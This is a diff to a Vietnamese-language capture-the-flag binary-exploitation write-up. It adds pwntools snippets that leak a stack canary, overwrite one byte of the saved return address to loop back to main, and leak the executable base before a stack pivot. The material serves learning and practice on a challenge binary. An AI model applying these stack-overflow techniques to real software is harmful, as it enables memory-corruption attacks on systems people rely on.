@@ -32,10 +32,24 @@ ________________________________________________________________________________
 
 Bước 1 :
 - Leak canary :
-
+'''python
+payload = b'A'*25
+sa(b'> ',payload)
+p.recvuntil(b'A'*25)
+canary_leak = u64(b'\x00'+p.recv(7))
+info(b'CANARY LEAK :'+ hex(canary_leak).encode())
+'''
 <img width="837" height="208" alt="image" src="https://github.com/user-attachments/assets/4b3d2f6d-4d5a-498d-b893-f5f6e3221934" />
 
 - Ghi đè 1 byte của địa chỉ rip đang trỏ đến là địa chỉ ngay sau hàm gift, Thay đổi địa chỉ trỏ đến sau hàm gift thành địa chỉ main
+
+```python
+payload = b'A'*24
+payload += p64(canary_leak)
+payload += b'B'*8
+payload += b'\xa2'  
+sa(b'> ',payload)
+```
 
 <img width="717" height="154" alt="image" src="https://github.com/user-attachments/assets/665965bd-299f-4abe-bdcd-0aaf8d38f66c" />
 
@@ -45,11 +59,21 @@ Bước 2 :
 - Ở ta cần leak thêm exe để chút nữa ta loop lại về hàm read của gift ở bên trong dễ hơn 
 - Nhập payload để Leak exe :
 
+```python
+payload = b'A'*0x28
+sa(b'> ',payload)
+```
 <img width="713" height="144" alt="image" src="https://github.com/user-attachments/assets/e8cfbbe6-b760-4da2-9e74-64dd325bcefb" />
 
-<img width="803" height="194" alt="image" src="https://github.com/user-attachments/assets/ee07d8df-776f-45be-b11f-605b153544c4" />
-
 - Loop về main để chuẩn bị leak stack:
+```python
+payload = b'A'*0x18
+payload += p64(canary_leak)
+payload += b'A'*8
+payload += p64(exe_main)
+sa(b'> ',payload)
+```
+<img width="803" height="194" alt="image" src="https://github.com/user-attachments/assets/ee07d8df-776f-45be-b11f-605b153544c4" />
 
 Bước 3 :
 - Tiếp theo ta Leak nốt stack để stack pivot :
